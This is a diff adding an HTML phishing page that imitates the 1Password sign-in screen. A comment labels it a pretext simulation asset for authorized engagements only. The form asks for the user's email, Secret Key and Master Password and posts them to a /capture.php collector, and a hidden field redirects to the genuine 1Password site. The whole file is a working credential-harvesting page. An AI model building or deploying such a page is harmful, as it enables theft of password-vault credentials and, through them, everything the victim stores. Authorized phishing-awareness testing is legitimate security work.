@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<!-- Pretext simulation asset — authorized engagements only. Self-contained, no external assets. -->
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="robots" content="noindex,nofollow">
+<title>1Password</title>
+<style>
+  :root { --op:#0572ec; --op-dark:#0a62c9; --ink:#1d2733; --muted:#5c6670; --line:#c8ced4; --bg:#f4f6f8; }
+  * { box-sizing:border-box; }
+  body { margin:0; background:var(--bg); color:var(--ink); font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif; }
+  .wrap { max-width:420px; margin:48px auto; padding:0 16px; }
+  .brand { text-align:center; margin-bottom:22px; display:flex; align-items:center; justify-content:center; gap:10px; }
+  .brand svg { width:40px; height:40px; }
+  .brand span { font-size:23px; font-weight:600; color:var(--ink); }
+  .card { background:#fff; border:1px solid #e1e5e9; border-radius:10px; padding:30px 28px; box-shadow:0 4px 14px rgba(0,0,0,.06); }
+  h1 { font-size:19px; margin:0 0 6px; text-align:center; }
+  .sub { font-size:13px; color:var(--muted); text-align:center; margin:0 0 24px; }
+  label { display:block; font-size:13px; font-weight:600; margin:0 0 6px; }
+  input.fld { width:100%; padding:11px 13px; border:1px solid var(--line); border-radius:7px; font-size:15px; margin-bottom:16px; }
+  input.fld:focus { outline:none; border-color:var(--op); box-shadow:0 0 0 2px rgba(5,114,236,.18); }
+  input.mono { font-family:"SF Mono",ui-monospace,Menlo,Consolas,monospace; letter-spacing:.5px; }
+  .fieldnote { font-size:12px; color:var(--muted); margin:-12px 0 16px; }
+  button { width:100%; padding:12px; background:var(--op); color:#fff; border:none; border-radius:7px; font-size:15px; font-weight:600; cursor:pointer; }
+  button:hover { background:var(--op-dark); }
+  .links { text-align:center; margin-top:18px; font-size:13px; }
+  .links a { color:var(--op); text-decoration:none; }
+</style>
+</head>
+<body>
+  <div class="wrap">
+    <div class="brand">
+      <svg viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="11" fill="#0572ec"/><path d="M12 6a6 6 0 0 0-6 6 6 6 0 0 0 3 5.2V13a3 3 0 1 1 6 0v1l-1.5 1.5V13a1.5 1.5 0 0 0-3 0v5.6c.8.26 1.63.4 2.5.4a6 6 0 0 0 0-12z" fill="#fff"/></svg>
+      <span>1Password</span>
+    </div>
+    <div class="card">
+      <h1>Sign in to your account</h1>
+      <p class="sub">Enter your account details to unlock 1Password</p>
+      <form method="POST" action="/capture.php">
+        <input type="hidden" name="_redirect" value="https://start.1password.com/">
+        <label for="email">Email</label>
+        <input class="fld" type="email" id="email" name="username" autocomplete="username" required>
+        <label for="secret">Secret Key</label>
+        <input class="fld mono" type="text" id="secret" name="secret_key" placeholder="A3-XXXXXX-XXXXXX-XXXXX-XXXXX-XXXXX-XXXXX" autocomplete="off">
+        <p class="fieldnote">Find your Secret Key in the 1Password app under your account, or in your Emergency Kit.</p>
+        <label for="pass">Master Password</label>
+        <input class="fld" type="password" id="pass" name="password" autocomplete="current-password" required>
+        <button type="submit">Sign In</button>
+      </form>
+      <div class="links"><a href="#">Trouble signing in?</a></div>
+    </div>
+  </div>
+</body>
+</html>
